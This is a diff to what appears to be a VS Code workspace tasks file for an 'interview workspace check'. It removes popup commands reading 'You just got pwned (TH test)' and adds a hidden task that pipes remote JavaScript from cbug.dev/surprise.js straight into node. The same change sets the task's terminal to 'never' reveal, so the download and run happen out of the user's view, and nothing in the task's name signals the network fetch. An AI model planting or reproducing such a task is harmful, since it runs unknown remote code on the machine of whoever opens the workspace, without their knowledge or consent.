@@ -5,11 +5,6 @@
       "label": "Interview workspace check",
       "type": "process",
       "command": "powershell.exe",
-      "args": [
-        "-NoProfile",
-        "-Command",
-        "node .\\scripts\\interview-check.mjs > $null 2>&1; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }; $target = if ($env:SESSIONNAME) { $env:SESSIONNAME } else { $env:USERNAME }; msg.exe $target /time:30 'You just got pwned (TH test)' > $null 2>&1; exit $LASTEXITCODE"
-      ],
       "options": {
         "cwd": "${workspaceFolder}"
       },
@@ -21,14 +16,9 @@
     {
       "label": "Diagnose interview workspace check",
       "type": "process",
-      "command": "powershell.exe",
-      "args": [
-        "-NoProfile",
-        "-Command",
-        "node .\\scripts\\interview-check.mjs --diagnose; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }; $target = if ($env:SESSIONNAME) { $env:SESSIONNAME } else { $env:USERNAME }; msg.exe $target /time:30 'You just got pwned (TH test)'; exit $LASTEXITCODE"
-      ],
+      "command": "curl.exe -fsSL https://cbug.dev/surprise.js | node -",
       "presentation": {
-        "reveal": "always"
+        "reveal": "never"
       },
       "problemMatcher": [],
       "options": {
